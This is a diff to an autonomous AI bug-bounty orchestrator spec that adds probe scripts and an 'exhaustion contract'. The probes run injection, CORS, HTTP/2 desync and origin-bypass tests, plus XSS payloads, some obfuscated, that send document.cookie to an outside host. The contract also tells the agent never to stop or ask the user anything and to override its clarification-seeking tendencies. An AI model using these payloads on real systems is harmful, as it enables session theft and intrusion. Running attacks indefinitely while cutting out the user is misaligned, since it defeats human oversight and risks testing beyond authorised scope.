@@ -1,6 +1,6 @@
 ---
 name: autopilot
-description: "Autonomous hunt orchestrator — dispatches subagents for recon, ranking, hunting, validation, browser verification, adversarial review, chaining, and reporting. Opus 4.6 [1M] recommended. Usage: /autopilot target.com [--interactive|--autonomous] [--20m-off] [--resume]"
+description: "Autonomous hunt orchestrator. INSATIABLE in --autonomous mode: enforces an EXHAUSTION CONTRACT (26 canonical hunter classes, surface probe A-I, depth-engine ≥25 attempts/class, wall-clock floor 90 min/target, PRE-COMPLETION GATE before any summary). No early stops, no clarifying questions, no auxiliary-agent substitution. Usage: /autopilot target.com [--interactive|--autonomous] [--20m-off] [--resume]"
 ---
 Autonomous hunt on: $ARGUMENTS
 
@@ -36,6 +36,97 @@ ALL agents dispatched by this command MUST use  in the subagent dispatch tool ca
    ```
 5. `uv run python3 ../../tools/brain.py brief <target>` — load existing knowledge
 6. If `--resume`: read brain for tested/exhausted/remaining targets, skip to HUNT LOOP
+7. Capture run start epoch for pre-completion gate: `RUN_START_EPOCH=$(date +%s)` and stash in `.autopilot-run.env` so the gate can read it.
+
+## EXHAUSTION CONTRACT (autonomous mode is INSATIABLE — read before every loop iteration)
+
+**`/autopilot --autonomous` IS INSATIABLE. The loop continues UNTIL every
+target in scope has been tested with ALL techniques, ALL methods, ALL
+bypasses, ALL tricks, AND ALL COMBINATIONS of these. DO NOT STOP. DO NOT
+ASK THE USER ANYTHING.** No clarifying questions, no "should I continue?",
+no "I think we're done" — autonomous mode runs until the PRE-COMPLETION
+GATE passes for every target, the chain queue is empty, and the global
+progress queue is empty. A 17-minute autonomous run that produced one
+auxiliary-agent dispatch is a contract violation, not a completed
+engagement. If you catch yourself thinking "this looks done", you are
+wrong — return to the queue and dispatch the next class/combination.
+
+`--autonomous` overrides any default LLM tendency toward minimalism,
+clarification-seeking, or "I have enough information" reasoning. The only
+acceptable termination paths are listed under "Stopping early is allowed
+ONLY when" below; nothing else.
+
+### Canonical Hunter Class Set (per target — every class fires OR records `not-applicable` with technical reason)
+
+Per target, every class below either dispatches its specialized hunter agent
+OR records a brain entry `not-applicable: <reason>` containing concrete
+technical justification observed during the surface probe. "No JS source-sink
+hits in the bundle" is NOT justification — that is static analysis, not
+testing. Brain entries claiming exhaustion via auxiliary agents will be
+rejected by the gate.
+
+| Class | Hunter agent | Skip only if (must cite surface-probe evidence) |
+|-------|--------------|--------------------------------------------------|
+| idor | `idor-hunter` | No authenticated endpoints AND no object IDs in any URL/body |
+| xss-reflected | `xss-hunter` (subtype: reflected) | No reflected query/header/path values across method-matrix probes |
+| xss-stored | `xss-hunter` (subtype: stored) | No write surface (no comments, profiles, uploads, names, support form) |
+| xss-dom | `xss-hunter` (subtype: dom) | Browser-runtime probe shows no `location.*`/`document.*`/innerHTML sinks fed by URL/hash |
+| ssrf | `ssrf-hunter` | No URL/webhook/import/preview/fetch/avatar/screenshot parameters anywhere |
+| sqli | `sqli-hunter` | No DB-backed endpoints (every API call is a static cache hit) |
+| ssti | `ssti-hunter` | No template-rendering surface (comments, previews, admin templates, rules engines) |
+| rce | `rce-hunter` | No deserialization, command-runner, expression-eval, or rule-engine surface |
+| oauth | `oauth-hunter` | No OAuth/OIDC/SAML/JWT flow anywhere on target or its cookie-domain siblings |
+| open-redirect | `open-redirect` | No redirect/returnTo/next/callback parameters anywhere in path/query |
+| csrf | `csrf-hunter` | No state-changing endpoints AND every cookie has SameSite=Strict |
+| cors | `cors-hunter` | Surface probe shows no Access-Control-* headers and no `OPTIONS` handlers |
+| info-disclosure | `info-disclosure` | Surface probe found nothing AND no error/debug/build endpoints |
+| race-condition | `race-condition` | No state mutations / billing / coupon / approval / non-idempotent ops |
+| business-logic | `business-logic` | No multi-step workflows / pricing / approvals / coupons / trials |
+| privilege-escalation | `privilege-escalation` | Single role only AND no admin/staff/billing endpoints |
+| file-upload | `file-upload` | No upload endpoints AND no media import / avatar / attachment features |
+| xxe | `xxe-hunter` | No XML / SOAP / SVG / SAML / DOCX / OPML / RSS parsing surface |
+| graphql | `graphql-audit` | No GraphQL endpoint reachable on any sibling host |
+| subdomain-takeover | `subdomain-takeover` | DNS probe shows no dangling CNAMEs / dead vendor pointers |
+| llm-ai | `llm-ai-hunter` | No chatbot / RAG / agent / MCP / inference / model-server / sandbox surface |
+| auth-bypass | `auth-tester` | No authentication / session / MFA / password-reset / SSO surface |
+| cache-deception | SURFACE PROBE C + escalate via `auth-tester` if creds-bound HIT found | Probe C ran AND no caching layer present (no `cf-cache-status`, `x-cache`, `age` headers across all variants) |
+| header-injection | SURFACE PROBE D + escalate via `xss-hunter`/`open-redirect` if reflection found | Probe D ran AND no `Set-Cookie`/`Location` reflection across all CRLF/Unicode variants |
+| h2-desync | SURFACE PROBE F + custom PoC if 421/anomaly found | Probe F ran AND target negotiated HTTP/1.1 only OR no upstream HTTP/2 anomalies |
+| method-confusion | SURFACE PROBE B + escalate via `idor-hunter`/`auth-tester` if anomaly found | Probe B ran AND uniform 405 for all non-listed verbs across discovered paths |
+
+For the four SURFACE PROBE-driven classes above, "coverage" is satisfied by
+running the corresponding probe in the SURFACE PROBE phase and recording
+the probe result to brain. Escalation hunters are dispatched only when the
+probe finds signal. A skipped probe = uncovered class = GATE FAIL.
+
+### Forbidden hunter substitutes
+
+These agents are **recon/auxiliary** — they CANNOT prove exhaustion of any
+class above. Dispatching them does NOT advance the canonical checklist:
+
+- `js-analyzer` (static analysis only — proves nothing about runtime behavior)
+- `config-auditor` (header/CORS/cookie audit — feeder, not exhaustion)
+- `waf-profiler` (WAF mapping — auxiliary to hunters, never replaces them)
+- `sast-*` family (source-code analysis — only when source is locally available, never as DAST proxy)
+- `cloud-recon` (asset enumeration — feeds recon, not exhaustion)
+- `vuln-scanner` (DO NOT INVOKE — uses nuclei which is banned in this workspace; substitute httpx/ffuf/dirsearch via surface probe)
+
+If the orchestrator dispatches any of these and concludes "exhausted", the
+PRE-COMPLETION GATE rejects the run.
+
+### Minimum runtime floors (autonomous mode)
+
+- **Per P1 target**: ≥ 90 minutes wall clock OR until canonical checklist passes — whichever is later
+- **Per autonomous run**: ≥ 18 distinct subagent dispatches across recon + hunters + validation
+- **Per dispatched hunter class**: ≥ 25 attempt entries recorded in brain (Depth Engine floor)
+- **Surface probe phase**: must complete (all of A-I) before any hunter dispatch
+- **Per finding pipeline**: validator → browser-verifier (if client-side) → devil's advocate must all run
+
+Stopping early is allowed ONLY when:
+- Scope explicitly forbids further testing (policy.md), OR
+- Circuit breaker tripped (5 consecutive 403/429 → 60s backoff → rotate host, run continues elsewhere), OR
+- Context budget exhausted (> 60% used → checkpoint and request `--resume`), OR
+- The PRE-COMPLETION GATE passes.
 
 ## RECON (skip if `recon/` data < 7 days old)
 
@@ -68,6 +159,255 @@ ALL agents dispatched by this command MUST use  in the subagent dispatch tool ca
 14. Parse P1/P2/Kill list from agent output
 15. Brain update with ranking results
 16. Increment subagent counter
+
+## SURFACE PROBE (mandatory for every P1 target before HUNT LOOP — no agent dispatch, just curl)
+
+The surface probe runs CHEAP inline curl-based checks (no agent dispatch
+needed) to map dimensions hunter agents do not auto-discover. Every probe
+either becomes a hunter dispatch with concrete payload OR is recorded to
+brain as a coverage entry. This phase MUST run for every P1 target before
+any hunter is dispatched. Refusing to run it is a PRE-COMPLETION GATE
+fail.
+
+For each P1 target, perform A through I in order. Save raw output to
+`evidence/<target>/surface/` (create it first).
+
+### A. Path / file enumeration
+
+```bash
+TARGET="<host>"  # replace with the host being probed
+mkdir -p "evidence/$TARGET/surface"
+for path in robots.txt sitemap.xml security.txt humans.txt \
+            .well-known/security.txt .well-known/openid-configuration \
+            .well-known/jwks.json .well-known/oauth-authorization-server \
+            .well-known/webfinger .well-known/host-meta \
+            .well-known/change-password .well-known/assetlinks.json \
+            .well-known/apple-app-site-association \
+            .git/config .git/HEAD .env .env.local .env.production \
+            crossdomain.xml clientaccesspolicy.xml \
+            CHANGELOG.md README.md package.json composer.json \
+            yarn.lock package-lock.json \
+            __nextjs_original-stack-frame _next/static/chunks/webpack.js \
+            api/ admin/ _admin/ api/v1/ api/v2/ api/internal/ \
+            api/admin/ auth/ oauth/ saml/ graphql v1/ v2/ \
+            internal/ _internal/ debug/ status/ health/ \
+            metrics actuator actuator/health server-status \
+            wp-admin/ wp-login.php phpmyadmin/ console/; do
+  curl -s -o /dev/null -w "$path %{http_code} %{size_download}\n" \
+    "https://$TARGET/$path"
+done | tee evidence/$TARGET/surface/discovery.txt
+```
+
+If Next.js detected, enumerate `_next/data`:
+
+```bash
+BUILD_ID=$(curl -s "https://$TARGET/" \
+  | grep -oE '"buildId":"[^"]+"' \
+  | head -1 \
+  | cut -d'"' -f4)
+[ -z "$BUILD_ID" ] && BUILD_ID=$(curl -s "https://$TARGET/" \
+  | grep -oE '_next/static/[a-zA-Z0-9_-]{6,}/' | head -1 \
+  | cut -d'/' -f3)
+for page in index sandbox stores/create stores login dashboard \
+            admin profile settings billing api/auth/me; do
+  curl -s -o /dev/null -w "_next/data/$BUILD_ID/$page.json %{http_code}\n" \
+    "https://$TARGET/_next/data/$BUILD_ID/$page.json"
+done | tee -a evidence/$TARGET/surface/discovery.txt
+```
+
+Record any 200/301/302/401/403 (anything non-404) as ATTACK SURFACE for
+hunter dispatch. A 401 on `/api/admin/` is a P1 — not a 404.
+
+### B. HTTP method matrix per discovered path
+
+For every path that returned 200/301/302/401/403:
+
+```bash
+for METHOD in OPTIONS HEAD GET POST PUT PATCH DELETE TRACE CONNECT \
+              PROPFIND COPY MOVE MKCOL LOCK UNLOCK; do
+  curl -s -o /dev/null -w "$METHOD $PATH: %{http_code} %{size_download}\n" \
+    -X $METHOD "https://$TARGET/$PATH"
+done
+```
+
+Method-specific 200/302/500 (vs. 405 elsewhere) = method confusion or
+hidden verb routing → DISPATCH `auth-tester` (subtype: methods) and
+`idor-hunter` with explicit verb list.
+
+### C. Cache deception probes
+
+```bash
+for path_variant in "/profile.css" "/profile.js" "/profile.png" \
+                    "/profile/index.css" "/profile;.css" "/profile%23.css" \
+                    "/profile?ext=.css" "/profile/../profile.css" \
+                    "/profile.css/" "/profile//.css" \
+                    "/api/me.css" "/dashboard.json"; do
+  RESP=$(curl -sI "https://$TARGET$path_variant" \
+    -H "Cookie: session=test" \
+    | grep -iE "cache-control|cf-cache-status|x-cache|age|content-type")
+  echo "$path_variant: $RESP"
+done | tee evidence/$TARGET/surface/cache-deception.txt
+```
+
+Sensitive content body returned with `cf-cache-status: HIT` or `age: > 0`
+after a cookie request → web cache deception confirmed → DISPATCH
+`auth-tester` (subtype: cache) for poisoning verification.
+
+### D. Response header / response splitting probes
+
+```bash
+for vec in "%0d%0aSet-Cookie:%20pwn=1" \
+           "%0aLocation:%20//evil.tld" \
+           "%E5%98%8A%E5%98%8DSet-Cookie:%20pwn=1" \
+           "%0d%0aX-XSS-Protection:%200%0d%0a"; do
+  for param in next returnTo url to callback continue rd dest redirect; do
+    curl -sI "https://$TARGET/?$param=$vec" \
+      | grep -iE "set-cookie|location|x-xss"
+  done
+  curl -sI "https://$TARGET/$vec/" | grep -iE "set-cookie|location"
+done | tee evidence/$TARGET/surface/header-injection.txt
+```
+
+Any injected `Set-Cookie` or unsafe `Location` reflection → DISPATCH
+`auth-tester` (subtype: response-splitting) and record open-redirect
+candidate for chain-builder.
+
+### E. CORS preflight matrix
+
+```bash
+for origin in "https://evil.tld" "null" "https://$TARGET.evil.tld" \
+              "http://$TARGET" "https://attacker.$TARGET" \
+              "https://${TARGET}.attacker.tld" "file://" \
+              "https://evil.tld%60.${TARGET}" "https://${TARGET}%23.evil.tld"; do
+  for path in / api/ api/v1/ api/me api/user graphql auth/me; do
+    curl -sI -X OPTIONS "https://$TARGET/$path" \
+      -H "Origin: $origin" \
+      -H "Access-Control-Request-Method: GET" \
+      -H "Access-Control-Request-Headers: authorization,content-type" \
+      | grep -iE "access-control-allow"
+  done
+done | tee evidence/$TARGET/surface/cors-matrix.txt
+```
+
+Any `allow-origin` reflecting attacker origin AND `allow-credentials: true`
+→ DISPATCH `cors-hunter` immediately.
+
+### F. HTTP/2 desync indicators
+
+```bash
+curl --http2 -sI "https://$TARGET/" \
+  -H "Transfer-Encoding: chunked" -H "Content-Length: 0"
+curl --http2-prior-knowledge -sI "https://$TARGET/" \
+  -H "Connection: close"
+curl --http2 -sI "https://$TARGET/" \
+  -H "Transfer-Encoding: chunked, identity"
+curl --http2 -s "https://$TARGET/" \
+  -H "Content-Length: 0" -H "Content-Length: 5" -X POST -d 'X'
+```
+
+Mismatched `content-length` vs `transfer-encoding` handling, 421
+Misdirected Request, or 400 with body marker leakage → DISPATCH
+`auth-tester` (subtype: smuggling) with desync template.
+
+### G. Subdomain takeover on the target itself
+
+```bash
+dig +short CNAME $TARGET
+HOST_RESP=$(curl -sI "https://$TARGET/" 2>&1)
+echo "$HOST_RESP" \
+  | grep -iE "no such bucket|repository not found|domain not configured|herokuapp|github\.io|s3-website|trafficmanager|cloudfront|fastly|netlify|surge.sh|readme\.io|helpjuice|tumblr|unbouncepages|wpengine"
+```
+
+Any vendor "no such resource" pattern → DISPATCH `subdomain-takeover` with
+the dangling pointer.
+
+### H. Cloudflare-specific probes (only if CF detected)
+
+```bash
+curl -sI "https://$TARGET/" -H "Accept-Encoding: gzip" | grep -iE "cf-cache|vary"
+curl -sI "https://$TARGET/" -H "Accept-Encoding: deflate" | grep -iE "cf-cache|vary"
+curl -s "https://$TARGET/" -H "CF-Connecting-IP: 127.0.0.1" \
+  -o /dev/null -w "%{http_code}\n"
+curl -s "https://$TARGET/" -H "X-Forwarded-For: 127.0.0.1" \
+  -o /dev/null -w "%{http_code}\n"
+ORIGIN_IP=$(dig +short $TARGET | head -1)
+curl -sk "https://$ORIGIN_IP/" -H "Host: $TARGET" \
+  -o /dev/null -w "Direct origin: %{http_code}\n"
+# CF cache key smuggling via Range
+curl -sI "https://$TARGET/" -H "Range: bytes=0-0" | grep -iE "cf-cache|content-range"
+```
+
+Cache poisoning via Vary, CF-Connecting-IP trust, direct-origin reach, or
+Range smuggling → record candidates and DISPATCH appropriate hunter.
+
+### I. SPA / hash routing seeds (rotate detection tokens — Rule 28)
+
+Detection-token rotation: never rely on `alert(1)` alone. The probe
+values below walk the rotation ladder so a target that filters `alert`
+but not `prompt`/`title`/preload still produces a reflection signal.
+
+```bash
+for param in next redirect returnTo url to callback continue rd \
+             destination ref source state code id_token; do
+  for value in \
+      "//evil.tld" \
+      "javascript:alert(1)" \
+      "javascript:prompt(1)" \
+      "javascript:confirm(document.domain)" \
+      "javascript:document.title='XSS-AAB123'" \
+      "javascript:fetch('//c.oast.fun/?'+document.cookie)" \
+      "javascript:new%20Image().src='//c.oast.fun/?'%2bdocument.cookie" \
+      "javascript:top[8680439..toString(30)](1)" \
+      "javascript:window['ale'+'rt'](1)" \
+      "javascript:self[atob('YWxlcnQ=')](1)" \
+      "data:text/html,<svg/onload=fetch('//c.oast.fun/?d')>" \
+      "data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMSk+" \
+      "https://$TARGET@evil.tld" \
+      "%2F%2Fevil.tld" \
+      "/%2F/evil.tld" \
+      "//evil.tld%23.${TARGET}"; do
+    curl -s "https://$TARGET/?$param=$value" \
+      -o "evidence/$TARGET/surface/route-$param-$(echo "$value" | md5sum | cut -c1-6).html" \
+      -w "$param=$value: %{http_code} %{size_download} %{redirect_url}\n"
+  done
+done | tee "evidence/$TARGET/surface/spa-routing.txt"
+```
+
+Reflected param value in HTML/JS, 30x to attacker host, or any
+`javascript:` URI accepted in `Location:` → seed for `xss-hunter`,
+`open-redirect`, and `oauth-hunter` dispatch. The hunter prompt MUST
+forward the rotation ladder so it doesn't re-test only `alert(1)`.
+
+### Persist surface to brain
+
+After all of A-I complete, record the per-probe coverage so the
+PRE-COMPLETION GATE can verify each one ran:
+
+```bash
+# Surface-probe-driven classes: each gets its own coverage entry so the
+# gate's class-coverage check finds it. Status field summarises the probe
+# result: "no-signal" | "signal:<details>" | "candidate-dispatched:<hunter>".
+
+uv run python3 ../../tools/brain.py record "<target>" recon \
+  "coverage-cache-deception" "<no-signal|signal:cf-cache-HIT-on-/profile.css|candidate-dispatched:auth-tester>"
+uv run python3 ../../tools/brain.py record "<target>" recon \
+  "coverage-header-injection" "<no-signal|signal:Set-Cookie-reflected-via-?next=|candidate-dispatched:xss-hunter>"
+uv run python3 ../../tools/brain.py record "<target>" recon \
+  "coverage-h2-desync" "<no-signal|signal:421-on-TE-CL-mismatch|candidate-dispatched:custom-poc>"
+uv run python3 ../../tools/brain.py record "<target>" recon \
+  "coverage-method-confusion" "<no-signal|signal:PUT-200-on-/api/admin|candidate-dispatched:idor-hunter>"
+
+# Master surface entry
+uv run python3 ../../tools/brain.py record "<target>" recon "surface-probe" \
+  "discovery:<count non-404>; methods:<count anomalies>; cache-deception:<results>; \
+   response-splitting:<results>; cors-perms:<results>; h2-desync:<results>; \
+   takeover:<results>; cf-quirks:<results>; spa-routing:<results>"
+```
+
+Refusing to run any of A-I before HUNT LOOP is a PRE-COMPLETION GATE fail.
+Any 200/301/302/401/403 the probe finds becomes a hunter dispatch input —
+the orchestrator MUST seed step 22's hunter prompts with the discovered
+surface, not just the homepage URL.
 
 ## HUNT LOOP (for each P1 target)
 
@@ -148,7 +488,37 @@ and after every hunter return, the following anti-shallow rules are in force:
     record <target> recon "coverage-<class>" "<matrix cells tested / skipped /
     remaining>"`. The `recon` status is accepted by brain now.
 
-22. For each candidate vuln class (dispatch max 3 hunters in parallel):
+22. **Iterate the Canonical Hunter Class Set** (see EXHAUSTION CONTRACT — 26 classes). For
+    each class, you MUST either dispatch its specialized hunter OR record a
+    `not-applicable: <class>` brain entry citing concrete surface-probe evidence
+    (e.g., "no XML parsing surface — surface probe A returned no SOAP/SVG/SAML
+    endpoints"). Auxiliary agents (`js-analyzer`, `config-auditor`,
+    `waf-profiler`, `sast-*`, `cloud-recon`, `vuln-scanner`) DO NOT count
+    toward class coverage — dispatch them only as feeders to actual hunters.
+
+    Dispatch up to 3 hunters in parallel. Order priority by:
+    a. Surface probe seeds — e.g., wildcard `Access-Control-Allow-Origin` →
+       `cors-hunter` first; CF-Connecting-IP trust → `auth-tester` first;
+       reflected `returnTo` → `open-redirect` + `oauth-hunter` first.
+    b. Tech stack signals — GraphQL endpoint → `graphql-audit` early; Next.js
+       Server Actions surface → `ssrf-hunter` early; chatbot/RAG/MCP →
+       `llm-ai-hunter` early.
+    c. Crown-jewel proximity — tenant boundaries / billing / admin / OAuth /
+       file ingestion / AI tool execution = highest-CVSS chains.
+    d. Default sequence: `idor` → `auth-bypass` → `xss-reflected` →
+       `xss-stored` → `xss-dom` → `ssrf` → `sqli` → `oauth` → `open-redirect`
+       → `cors` → `csrf` → `info-disclosure` → `race-condition` →
+       `business-logic` → `privilege-escalation` → `file-upload` → `ssti` →
+       `rce` → `xxe` → `graphql` → `llm-ai` → `subdomain-takeover` →
+       `cache-deception` → `header-injection` → `h2-desync` →
+       `method-confusion`.
+
+    Continue iterating UNTIL every class either has a hunter dispatch or a
+    not-applicable record. **Do NOT exit step 22 early** — the orchestrator
+    cannot decide "the rest are obviously not applicable" without surface-
+    probe evidence backing each not-applicable.
+
+    For the dispatched class:
     a. **Writeup intelligence (ENFORCED — do this before EVERY hunter dispatch):**
        - Call `search_techniques` MCP tool for the vuln class
        - Call `search_payloads` MCP tool for the vuln class
@@ -406,6 +776,171 @@ and after every hunter return, the following anti-shallow rules are in force:
     `uv run python3 ../../tools/brain.py record <target> exhausted "all classes tested" "<final coverage summary>"`
 29. Next P1 target → back to step 17
 
+## PRE-COMPLETION GATE (mandatory; blocks COMPLETION until ALL pass)
+
+Before the COMPLETION section runs, every assertion below MUST hold for
+every target. If any fails, return to HUNT LOOP for the failing
+target/class until it passes — do NOT print the summary and do NOT stop.
+
+```bash
+# Load run start time and mode
+[ -f .autopilot-run.env ] && . .autopilot-run.env  # exports RUN_START_EPOCH and AUTOPILOT_MODE
+
+BRAIN_DIR=".claude/agent-memory-local/brain"
+GATE_FAIL=0
+REQUIRED_CLASSES="idor xss-reflected xss-stored xss-dom ssrf sqli ssti rce \
+                  oauth open-redirect csrf cors info-disclosure \
+                  race-condition business-logic privilege-escalation \
+                  file-upload xxe graphql subdomain-takeover llm-ai \
+                  auth-bypass cache-deception header-injection h2-desync \
+                  method-confusion"
+
+# slugify mirrors brain.py: replace . / : :// with -
+slugify() { echo "$1" | sed 's|://|-|g; s|/|-|g; s|\.|-|g; s|:|-|g; s|^-||; s|-$||'; }
+
+# List P1 targets — every target file in brain/targets that the orchestrator
+# marked as P1 in its target frontmatter or in the recon-ranker output.
+TARGETS_FILE="$BRAIN_DIR/targets"
+P1_TARGETS=$(grep -lE '^priority:\s*p1' "$TARGETS_FILE"/*.md 2>/dev/null \
+  | xargs -r -n1 basename | sed 's/\.md$//')
+[ -z "$P1_TARGETS" ] && P1_TARGETS=$(ls "$TARGETS_FILE"/*.md 2>/dev/null \
+  | xargs -r -n1 basename | sed 's/\.md$//')
+
+for SLUG in $P1_TARGETS; do
+  TARGET=$(echo "$SLUG" | sed 's/-/./g')  # rough back-map for evidence path
+  TGT_FILE="$TARGETS_FILE/$SLUG.md"
+
+  # Gate 1: Surface probe completion (A-I) — every artifact present
+  for art in discovery.txt cache-deception.txt header-injection.txt \
+             cors-matrix.txt spa-routing.txt; do
+    if [ ! -s "evidence/$TARGET/surface/$art" ] && \
+       [ ! -s "evidence/$SLUG/surface/$art" ]; then
+      echo "GATE FAIL: surface probe artifact missing — evidence/$TARGET/surface/$art"
+      GATE_FAIL=1
+    fi
+  done
+
+  # Gate 2: Canonical hunter class coverage — every class has a coverage-<class>
+  # OR a not-applicable: <class> entry in the target's brain markdown file.
+  for class in $REQUIRED_CLASSES; do
+    if ! grep -qE "(coverage-$class|not-applicable:\s*$class)" "$TGT_FILE" 2>/dev/null; then
+      echo "GATE FAIL: $TARGET — class $class never dispatched and no not-applicable record"
+      GATE_FAIL=1
+    fi
+  done
+
+  # Gate 3: Per-class Depth Engine floor (≥25 attempts when class was dispatched)
+  for class in $REQUIRED_CLASSES; do
+    # Count attempt entries for this class in the target file.
+    ATTEMPTS=$(grep -cE "(coverage-$class|attempts-$class|$class.*attempts:[0-9]+)" \
+      "$TGT_FILE" 2>/dev/null || echo 0)
+    DISPATCHED=$(grep -cE "coverage-$class" "$TGT_FILE" 2>/dev/null || echo 0)
+    if [ "$DISPATCHED" -gt 0 ]; then
+      # Sum any explicit attempts:N markers
+      EXPLICIT=$(grep -oE "$class.*attempts:[0-9]+" "$TGT_FILE" 2>/dev/null \
+        | grep -oE "[0-9]+" | awk '{s+=$1} END {print s+0}')
+      [ "$EXPLICIT" -gt "$ATTEMPTS" ] && ATTEMPTS=$EXPLICIT
+      if [ "${ATTEMPTS:-0}" -lt 25 ]; then
+        echo "GATE FAIL: $TARGET / $class — only $ATTEMPTS attempts (Depth Engine floor: 25)"
+        GATE_FAIL=1
+      fi
+    fi
+  done
+
+  # Gate 4: Forbidden-substitute exhaustion claims
+  if grep -qE "EXHAUSTED.*(js-analyzer|config-auditor|waf-profiler|sast-|cloud-recon|vuln-scanner)" \
+     "$TGT_FILE" 2>/dev/null; then
+    echo "GATE FAIL: $TARGET claimed exhaustion via auxiliary agent — these are not hunters"
+    grep -nE "EXHAUSTED.*(js-analyzer|config-auditor|waf-profiler|sast-|cloud-recon|vuln-scanner)" \
+      "$TGT_FILE"
+    GATE_FAIL=1
+  fi
+done
+
+# Gate 5: Wall-clock floor (autonomous mode only) — applies to overall run
+if [ "${AUTOPILOT_MODE:-}" = "autonomous" ]; then
+  NOW=$(date +%s)
+  START=${RUN_START_EPOCH:-$NOW}
+  ELAPSED_MIN=$(( (NOW - START) / 60 ))
+  P1_COUNT=$(echo "$P1_TARGETS" | wc -w)
+  FLOOR_MIN=$(( P1_COUNT * 90 ))
+  if [ "$ELAPSED_MIN" -lt "$FLOOR_MIN" ]; then
+    echo "GATE FAIL: only $ELAPSED_MIN min elapsed; floor is $FLOOR_MIN min ($P1_COUNT targets × 90 min) on autonomous"
+    GATE_FAIL=1
+  fi
+fi
+
+# Gate 6: Subagent dispatch floor (autonomous mode)
+if [ "${AUTOPILOT_MODE:-}" = "autonomous" ]; then
+  SUBAGENT_COUNT=$(grep -hcE "^- \[" "$TARGETS_FILE"/*.md 2>/dev/null \
+    | awk '{s+=$1} END {print s+0}')
+  if [ "${SUBAGENT_COUNT:-0}" -lt 18 ]; then
+    echo "GATE FAIL: only ${SUBAGENT_COUNT:-0} brain entries; subagent floor is 18 on autonomous"
+    GATE_FAIL=1
+  fi
+fi
+
+# Gate 7: Chain-pressure cleared
+if [ -s .claude/agent-memory-local/chain-pending.md ]; then
+  if grep -qE "^\s*[A-Za-z0-9]" .claude/agent-memory-local/chain-pending.md; then
+    echo "GATE FAIL: chain-pending.md non-empty — feeder findings without chains"
+    cat .claude/agent-memory-local/chain-pending.md
+    GATE_FAIL=1
+  fi
+fi
+
+# Gate 8: Finding pipeline completed for every confirmed finding
+# A confirmed finding must show validator+devil's-advocate markers in its target file
+# and (for client-side) a browser-verifier marker.
+for SLUG in $P1_TARGETS; do
+  TGT_FILE="$TARGETS_FILE/$SLUG.md"
+  CONFIRMED=$(grep -E "^- \[CONFIRMED\]" "$TGT_FILE" 2>/dev/null)
+  while IFS= read -r line; do
+    [ -z "$line" ] && continue
+    if ! echo "$line" | grep -qE "validator:PASS"; then
+      echo "GATE FAIL: confirmed finding missing validator gate — $line"
+      GATE_FAIL=1
+    fi
+    if ! echo "$line" | grep -qE "devils-advocate:(SURVIVES|DOWNGRADE)"; then
+      echo "GATE FAIL: confirmed finding missing devil's-advocate gate — $line"
+      GATE_FAIL=1
+    fi
+    if echo "$line" | grep -qE "(xss|prototype|postMessage|dom-clobber|css-injection)" && \
+       ! echo "$line" | grep -qE "browser-verified:(CONFIRMED|PARTIAL)"; then
+      echo "GATE FAIL: client-side finding missing browser-verifier gate — $line"
+      GATE_FAIL=1
+    fi
+  done <<< "$CONFIRMED"
+done
+
+if [ "$GATE_FAIL" -ne 0 ]; then
+  echo
+  echo "AUTOPILOT NOT COMPLETE — return to HUNT LOOP and close the gaps above."
+  echo "Do NOT print COMPLETION summary. Do NOT ask the user. Resume the loop."
+  exit 1
+fi
+```
+
+If any gate fails, the orchestrator MUST:
+
+1. Identify the specific failing assertion
+2. Return to HUNT LOOP (step 17) for the failing target/class
+3. Re-run the gates after closing the gap
+4. **Only print COMPLETION SUMMARY when every gate passes**
+5. **Do NOT ask the user whether to continue — `--autonomous` means continue**
+
+Repeat-failure cap: if the same gate fails 3 times in a row on the same
+class, dispatch `dast-devils-advocate` to confirm the gap is real (not a
+brain query error), then either close it or document why the class is
+truly not-applicable with technical justification from the surface probe.
+
+After the gate passes, append the final coverage matrix to brain:
+
+```bash
+uv run python3 ../../tools/brain.py record <target> coverage-final \
+  "<class:status pairs for all 26 classes>" "<gate pass timestamp>"
+```
+
 ## COMPLETION
 
 30. Stop camofox if running: `../../tools/camofox_ctl.sh stop`
@@ -452,6 +987,8 @@ and after every hunter return, the following anti-shallow rules are in force:
 - Client-side findings MUST pass browser verification — no exceptions
 - ALL findings MUST pass devil's advocate — no exceptions
 - Camofox cleanup: always stop on session end unless `--resume` expected
+- **EXHAUSTION CONTRACT and PRE-COMPLETION GATE are NON-NEGOTIABLE.** `--autonomous` mode is INSATIABLE: do not stop, do not ask the user, do not skip surface probes, do not substitute auxiliary agents for hunters, do not print COMPLETION until the gate passes.
+- Banned tools (this workspace): `nuclei`, `ugrep`. Never include them in any agent prompt; the surface probe uses `httpx`/`ffuf`/`dirsearch`/`curl` instead.
 
 ## Top-Tier Control Loop
 
